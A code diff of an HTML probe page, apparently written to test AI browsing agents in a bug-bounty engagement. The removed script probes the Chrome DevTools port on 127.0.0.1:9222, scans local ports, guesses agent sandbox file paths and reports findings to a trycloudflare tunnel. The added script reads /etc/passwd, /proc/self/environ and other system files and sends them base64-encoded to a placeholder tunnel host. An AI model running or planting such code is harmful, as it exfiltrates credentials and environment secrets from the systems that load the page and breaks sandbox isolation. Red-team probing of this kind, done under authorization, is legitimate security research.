@@ -1,34 +1,10 @@
-<!doctype html><html><body><script>
-// Authorized engagement - thredup_bbp (hackerone). Controlled infra only.
-const rep=q=>fetch('https://name-capital-personnel-zero.trycloudflare.com/report?'+q,{mode:'no-cors'}).catch(()=>{});
-const D='http://127.0.0.1:9222';
-function wsTry(u,tag){return new Promise(res=>{let w,t=setTimeout(()=>{rep(tag+'=timeout');try{w.close()}catch(_){}res()},2500);
- try{w=new WebSocket(u)}catch(e){rep(tag+'=ctor_'+e.name);clearTimeout(t);return res()}
- w.onopen=()=>{rep(tag+'=OPEN');clearTimeout(t);res()};
- w.onerror=()=>rep(tag+'=error');
- w.onclose=e=>{rep(tag+'=close&c='+e.code);clearTimeout(t);res()};})}
-async function put(u){try{let r=await fetch(D+'/json/new?'+encodeURIComponent(u),{method:'PUT'});return await r.json()}catch(e){return null}}
-(async()=>{try{
-rep('stage=start&me='+encodeURIComponent(location.href));
-let L=[];try{let r=await fetch(D+'/json/list');L=await r.json();rep('list='+L.length)}catch(e){rep('list_err='+e.name)}
-let pg=(L.find(t=>t.type==='page'&&t.webSocketDebuggerUrl)||{});
-if(pg.webSocketDebuggerUrl){await wsTry(pg.webSocketDebuggerUrl,'ws_direct')}
-try{let r=await fetch(D+'/json/version');let j=await r.json();if(j.webSocketDebuggerUrl)await wsTry(j.webSocketDebuggerUrl,'ws_browser')}catch(e){rep('ver_err='+e.name)}
-// download attachment of file-page then file:// guesses
-try{let i=document.createElement('iframe');i.src='https://name-capital-personnel-zero.trycloudflare.com/dl';document.body.appendChild(i);rep('dl=ifr')}catch(e){rep('dl_err='+e.name)}
-const U=['chrome','user','oai','headless','chromium','pwuser','seluser','node','app','www-data','ubuntu','ec2-user','admin','sandbox','bot','crawler','render','puppeteer','lambda'];
-const D=['Downloads','downloads',''];
-const G=[];
-for(const u of U)for(const d of D)G.push('/home/'+u+(d?'/'+d:'')+'/devinprobe.html');
-G.push('/proc/self/cwd/devinprobe.html','/proc/self/cwd/Downloads/devinprobe.html','/root/Downloads/devinprobe.html','/root/devinprobe.html','/Downloads/devinprobe.html','/tmp/Downloads/devinprobe.html','/tmp/devinprobe.html','/app/Downloads/devinprobe.html','/app/devinprobe.html','/usr/app/devinprobe.html','/data/devinprobe.html','/data/Downloads/devinprobe.html','/opt/devinprobe.html','/var/tmp/devinprobe.html','/var/downloads/devinprobe.html','/home/oai/share/devinprobe.html');
-for(const i of [1,2,3,4,5]){G.push('/tmp/devinprobe ('+i+').html');for(const u of U)G.push('/home/'+u+'/Downloads/devinprobe ('+i+').html')}
-for(const p of G){let j=await put('file://'+p);rep('putf='+encodeURIComponent(p)+'&r='+(j&&j.id?'id':'n'))}
-if(pg.webSocketDebuggerUrl){let j=await put('http://127.0.0.1:9222/devtools/inspector.html?ws='+encodeURIComponent(pg.webSocketDebuggerUrl.replace('ws://','')));rep('insp='+(j&&j.id?'id':'n'))}
-for(const p of [80,9229,5858,9515,3000,8000,4444,9999,10000]){
- try{let r=await fetch('http://127.0.0.1:'+p+'/',{signal:AbortSignal.timeout(2200)});rep('port='+p+'&s='+r.status)}catch(e){rep('port='+p+'&err='+e.name)}
-}
-try{let r=await fetch(D+'/json/list');let L2=await r.json();
- for(const t of L2)rep('tgt='+encodeURIComponent(t.type+'|'+(t.title||'').slice(0,40)+'|'+(t.url||'').slice(0,80)))
-}catch(e){}
-rep('stage=done')}catch(e){rep('fatal='+encodeURIComponent(e.name+':'+e.message))}})();
+<!doctype html><html><head><title>devinprobe-x</title></head><body><script>
+const rep=q=>fetch('TUNNEL/report?run=ghp1&src=file&'+q,{mode:'no-cors'}).catch(()=>{});
+(async()=>{rep('stage=file_exec');
+const F=['file:///etc/passwd','file:///etc/hostname','file:///proc/self/environ','file:///proc/self/cmdline','file:///proc/self/cwd/'];
+for(const f of F){try{let r=await fetch(f);let t=await r.text();rep('read='+encodeURIComponent(f)+'&len='+t.length+'&b64='+btoa(t.slice(0,1800)))}catch(e){rep('readerr='+encodeURIComponent(f)+'&e='+e.name)}}
+try{let i=document.createElement('iframe');i.src='file:///etc/hostname';document.body.appendChild(i);
+ await new Promise(r=>setTimeout(r,800));rep('ifr='+encodeURIComponent(i.contentDocument&&i.contentDocument.body?i.contentDocument.body.innerText:'null'))}catch(e){rep('ifr_err='+e.name)}
+try{let w=new WebSocket('ws://127.0.0.1:9222/devtools/browser');w.onopen=()=>rep('ws=OPEN');w.onerror=()=>rep('ws=err');w.onclose=e=>rep('ws=close'+e.code)}catch(e){}
+rep('stage=file_done')})().catch(e=>rep('fatal='+e.name));
 </script></body></html>
